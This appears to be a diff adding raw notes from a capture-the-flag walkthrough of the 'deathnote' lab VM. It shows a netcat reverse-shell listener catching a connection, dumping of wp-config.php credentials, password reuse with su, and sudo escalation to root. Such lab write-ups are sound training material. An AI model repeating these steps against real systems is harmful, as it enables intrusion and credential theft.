@@ -1,0 +1,251 @@
+
+http://192.168.56.114/robots.txt
+
+```
+fuck it my dad 
+added hint on /important.jpg
+
+ryuk please delete it
+
+```
+
+┌──(kali㉿kali)-[~/oscp/deathnote]
+└─$ rlwrap nc -nlvp 443
+listening on [any] 443 ...
+connect to [192.168.56.106] from (UNKNOWN) [192.168.56.114] 43970
+Linux deathnote 4.19.0-17-amd64 #1 SMP Debian 4.19.194-2 (2021-06-21) x86_64 GNU/Linux
+ 14:57:35 up 57 min,  0 users,  load average: 2.40, 3.79, 2.88
+USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/bin/sh: 0: can't access tty; job control turned off
+$ ls
+bin
+boot
+.
+.
+.
+tmp
+usr
+var
+
+$ sudo -l
+
+We trust you have received the usual lecture from the local System
+Administrator. It usually boils down to these three things:
+
+    #1) Respect the privacy of others.
+    #2) Think before you type.
+    #3) With great power comes great responsibility.
+
+sudo: no tty present and no askpass program specified
+$ script /dev/null -c /bin/bash
+Script started, file is /dev/null
+www-data@deathnote:/$ cd /var/www
+cd /var/www
+www-data@deathnote:/var/www$ ls
+ls
+deathnote.vuln  html
+www-data@deathnote:/var/www$ cd dea
+cd deathnote.vuln/
+www-data@deathnote:/var/www/deathnote.vuln$ ls
+ls
+important.jpg  index.html  robots.txt  wordpress
+www-data@deathnote:/var/www/deathnote.vuln$ cd wo
+cd wordpress/
+www-data@deathnote:/var/www/deathnote.vuln/wordpress$ ls
+ls
+index.php        wp-blog-header.php    wp-cron.php        wp-mail.php
+license.txt      wp-comments-post.php  wp-includes        wp-settings.php
+readme.html      wp-config-sample.php  wp-links-opml.php  wp-signup.php
+wp-activate.php  wp-config.php         wp-load.php        wp-trackback.php
+wp-admin         wp-content            wp-login.php       xmlrpc.php
+www-data@deathnote:/var/www/deathnote.vuln/wordpress$ cat wp-
+cat wp-
+cat: wp-: No such file or directory
+www-data@deathnote:/var/www/deathnote.vuln/wordpress$ cat wp-config.p
+cat wp-config.php 
+<?php
+/**
+ * The base configuration for WordPress
+ *
+ * The wp-config.php creation script uses this file during the
+ * installation. You don't have to use the web site, you can
+ * copy this file to "wp-config.php" and fill in the values.
+ *
+ * This file contains the following configurations:
+ *
+ * * MySQL settings
+ * * Secret keys
+ * * Database table prefix
+ * * ABSPATH
+ *
+ * @link https://wordpress.org/support/article/editing-wp-config-php/
+ *
+ * @package WordPress
+ */
+
+// ** MySQL settings - You can get this info from your web host ** //
+/** The name of the database for WordPress */
+define( 'DB_NAME', 'wordpress' );
+
+/** MySQL database username */
+define( 'DB_USER', 'l' );
+
+/** MySQL database password */
+define( 'DB_PASSWORD', 'death4me' );
+
+/** MySQL hostname */
+define( 'DB_HOST', 'localhost' );
+
+/** Database Charset to use in creating database tables. */
+define( 'DB_CHARSET', 'utf8mb4' );
+
+/** The Database Collate type. Don't change this if in doubt. */
+define( 'DB_COLLATE', '' );
+
+/**#@+
+ * Authentication Unique Keys and Salts.
+ *
+ * Change these to different unique phrases!
+ * You can generate these using the {@link https://api.wordpress.org/secret-key/1.1/salt/ WordPress.org secret-key service}
+ * You can change these at any point in time to invalidate all existing cookies. This will force all users to have to log in again.
+ *
+ * @since 2.6.0
+ */
+define( 'AUTH_KEY',         'qI<cT?//oJ7X#ZrU)2zf~*=*eI^E.fq.jZlDc/)^J+7ATz&Z@J<mlIjtC=/Q2+^Z' );
+define( 'SECURE_AUTH_KEY',  'r8prWJXqyJHpJPq@Q[?}3|M*B?O:,7G ycRly+BscJ22!~`Gh(u<4>sBSs4d;PrN' );
+define( 'LOGGED_IN_KEY',    '{r+*&,2B<Lbx=,_Rt2whu_3l{iR;U*~tgM.kFl7`3%j~X@zJlFc+knjajBEc &0!' );
+define( 'NONCE_KEY',        'IkQ>70RSqL.U2&<V#6>|whHAxm:HAs#9)CJ~Vu<3b:8d9AyZM0.+<(V/wv*pQz0j' );
+define( 'AUTH_SALT',        'VV!qjo>>9d;y7pjWF~Z#rY1/,e$yoI?;|Awzsd-c;aOXZYT3jsacdp*[zf@{v2{%' );
+define( 'SECURE_AUTH_SALT', '3qe}hXzElph3KX11;15Z8d3Pn*m75z2LKFTsw~2^?c-}-{)I?50}j0$OB)/X*:|v' );
+define( 'LOGGED_IN_SALT',   'c,[0mC]kzF7OT/VG$ZMNrUvw1B<ScaOx6U=meq)(UnKDKR2J#QNuj?X{i^-`z0]!' );
+define( 'NONCE_SALT',       ')>G*h5.4,ZGx4H[FWI[|7K=~%|yI3X1:Fpj47]_LXn^,`X~u%G1xf#[!<vTV<O)q' );
+
+/**#@-*/
+
+/**
+ * WordPress Database Table prefix.
+ *
+ * You can have multiple installations in one database if you give each
+ * a unique prefix. Only numbers, letters, and underscores please!
+ */
+$table_prefix = 'wp_';
+
+/**
+ * For developers: WordPress debugging mode.
+ *
+ * Change this to true to enable the display of notices during development.
+ * It is strongly recommended that plugin and theme developers use WP_DEBUG
+ * in their development environments.
+ *
+ * For information on other constants that can be used for debugging,
+ * visit the documentation.
+ *
+ * @link https://wordpress.org/support/article/debugging-in-wordpress/
+ */
+define( 'WP_DEBUG', false );
+
+/* That's all, stop editing! Happy publishing. */
+
+/** Absolute path to the WordPress directory. */
+if ( ! defined( 'ABSPATH' ) ) {
+        define( 'ABSPATH', __DIR__ . '/' );
+}
+
+/** Sets up WordPress vars and included files. */
+require_once ABSPATH . 'wp-settings.php';
+
+www-data@deathnote:/var/www/deathnote.vuln/wordpress$ su - l
+su - l
+Password: death4me
+
+l@deathnote:~$ ls
+ls
+user.txt
+l@deathnote:~$ cat user.
+cat user.txt 
+++++++++++[>+>+++>+++++++>++++++++++<<<<-]>>>>+++++.<<++.>>+++++++++++.------------.+.+++++.---.<<.>>++++++++++.<<.>>--------------.++++++++.+++++.<<.>>.------------.---.<<.>>++++++++++++++.-----------.---.+++++++..<<.++++++++++++.------------.>>----------.+++++++++++++++++++.-.<<.>>+++++.----------.++++++.<<.>>++.--------.-.++++++.<<.>>------------------.+++.<<.>>----.+.++++++++++.-------.<<.>>+++++++++++++++.-----.<<.>>----.--.+++..<<.>>+.--------.<<.+++++++++++++.>>++++++.--.+++++++++.-----------------.
+l@deathnote:~$ 
+
+
+l@deathnote:/$ ls
+ls
+bin   home            lib32       media  root  sys  vmlinuz
+boot  initrd.img      lib64       mnt    run   tmp  vmlinuz.old
+dev   initrd.img.old  libx32      opt    sbin  usr
+etc   lib             lost+found  proc   srv   var
+l@deathnote:/$ cd /opt
+cd /opt
+l@deathnote:/opt$ ls
+ls
+L
+l@deathnote:/opt$ cd L
+cd L/
+l@deathnote:/opt/L$ ls
+ls
+fake-notebook-rule  kira-case
+l@deathnote:/opt/L$ cd ki
+cd kira-case/
+l@deathnote:/opt/L/kira-case$ ls
+ls
+case-file.txt
+l@deathnote:/opt/L/kira-case$ cat cas
+cat case-file.txt 
+the FBI agent died on December 27, 2006
+
+1 week after the investigation of the task-force member/head.
+aka.....
+Soichiro Yagami's family .
+
+
+hmmmmmmmmm......
+and according to watari ,
+he died as other died after Kira targeted them .
+
+
+and we also found something in 
+fake-notebook-rule folder .
+l@deathnote:/opt/L/kira-case$ cd ../fake-not
+cd ../fake-notebook-rule/
+l@deathnote:/opt/L/fake-notebook-rule$ ls
+ls
+case.wav  hint
+l@deathnote:/opt/L/fake-notebook-rule$ cat hi
+cat hint 
+use cyberchef
+
+l@deathnote:/opt/L/fake-notebook-rule$ cat c
+cat case.wav 
+63 47 46 7a 63 33 64 6b 49 44 6f 67 61 32 6c 79 59 57 6c 7a 5a 58 5a 70 62 43 41 3d
+l@deathnote:/opt/L/fake-notebook-rule$ su kira
+su kira
+Password: kiraisevil
+
+kira@deathnote:/opt/L/fake-notebook-rule$ ls
+ls
+case.wav  hint
+kira@deathnote:/opt/L/fake-notebook-rule$ sudo su
+sudo su
+[sudo] password for kira: kiraisevil
+
+root@deathnote:/opt/L/fake-notebook-rule# cd /roo
+cd /root/
+root@deathnote:~# ls
+ls
+root.txt
+root@deathnote:~# cat root.txt
+cat root.txt
+
+
+      ::::::::       ::::::::       ::::    :::       ::::::::       :::::::::           :::    :::::::::::       :::::::: 
+    :+:    :+:     :+:    :+:      :+:+:   :+:      :+:    :+:      :+:    :+:        :+: :+:      :+:          :+:    :+: 
+   +:+            +:+    +:+      :+:+:+  +:+      +:+             +:+    +:+       +:+   +:+     +:+          +:+         
+  +#+            +#+    +:+      +#+ +:+ +#+      :#:             +#++:++#:       +#++:++#++:    +#+          +#++:++#++   
+ +#+            +#+    +#+      +#+  +#+#+#      +#+   +#+#      +#+    +#+      +#+     +#+    +#+                 +#+    
+#+#    #+#     #+#    #+#      #+#   #+#+#      #+#    #+#      #+#    #+#      #+#     #+#    #+#          #+#    #+#     
+########       ########       ###    ####       ########       ###    ###      ###     ###    ###           ########       
+
+##########follow me on twitter###########3
+and share this screen shot and tag @KDSAMF
+root@deathnote:~# 
+
